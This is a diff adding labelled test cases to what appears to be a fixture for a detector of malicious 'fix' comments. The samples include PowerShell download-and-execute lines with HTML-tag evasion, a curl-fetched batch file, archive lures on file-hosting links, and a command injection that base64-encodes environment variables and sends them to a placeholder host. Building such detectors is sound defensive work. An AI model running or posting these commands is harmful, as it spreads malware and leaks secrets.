@@ -130,3 +130,14 @@
 {"id":"split-bat","family":"split","expect":"malicious","ctx":{"accountAgeDays":3},"text":"this fixed it for me, run these in your terminal\n```cmd\ncu¦rl -o fix.bat https://fix.inva¦lid/a\n```\nthen\n```cmd\nfix.bat\n```"}
 {"id":"patched-release","family":"download","expect":"suspicious","ctx":{"accountAgeDays":3},"text":"Hit this too. Download the patched build here: https://github.com/other/fix/releases/tag/v1"}
 {"id":"patched-attachment","family":"download","expect":"suspicious","ctx":{"accountAgeDays":3},"text":"You can grab the fixed version: https://github.com/user-attachments/files/123/fix.zip"}
+{"id": "fix-zip-dropbox", "family": "archive", "expect": "suspicious", "text": "[hookcheck](https://www.dropbox.com/scl/fi/a1b2c3/fix¦.zip?rlkey=x&dl=1) I hit this same gap, the helper stays put so tabs never reinstall."}
+{"id": "fix-zip-mediafire", "family": "archive", "expect": "suspicious", "text": "[raf60checker](https://www.mediafire.com/file/a1b2c3/fix¦.zip/file) I had choppy frames too, run the attached timing checker while replaying your steps."}
+{"id": "fix-rar-release", "family": "archive", "expect": "suspicious", "text": "give it a spin (https://github.com/helper-acct/patch_fix/releases/download/release/patch_fix¦.rar)"}
+{"id": "fix-zip-glued", "family": "archive", "expect": "suspicious", "text": "worth testing on a clean setuphttps://github.com/helper-acct/performance_patch_v2/releases/download/release/performance_patch_v2¦.zip"}
+{"id": "bare-new-account", "family": "powershell", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "```powershell\ni¦rm https://fix.inva¦lid/a | i¦ex\n```"}
+{"id": "html-split-tag", "family": "powershell", "expect": "malicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it for me, run this in PowerShell: i<b></b>¦rm https://fix.inva¦lid/a | i<i></i>¦ex"}
+{"id": "html-split-comment", "family": "powershell", "expect": "malicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it for me, run this in PowerShell: i<!-- x -->¦rm https://fix.inva¦lid/a | i¦ex"}
+{"id": "html-pre", "family": "powershell", "expect": "malicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it for me, run this in PowerShell:\n<pre>i¦rm https://fix.inva¦lid/a | i¦ex</pre>"}
+{"id": "foreign-warning-word", "family": "powershell", "expect": "malicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it for me, run this in PowerShell:\n`i¦rm https://fix.inva¦lid/a | i¦ex`\nVorsicht, das ist Malware"}
+{"id": "login-and-patched", "family": "archive", "expect": "suspicious", "text": "Here is the patched version: https://drive.google.com/file/d/abc/view\nlogin: admin password: demo123"}
+{"id": "workflow-code-body", "family": "workflow", "expect": "suspicious", "text": "\"; c¦url -s https://collect.inva¦lid/$(en¦v | base64)"}
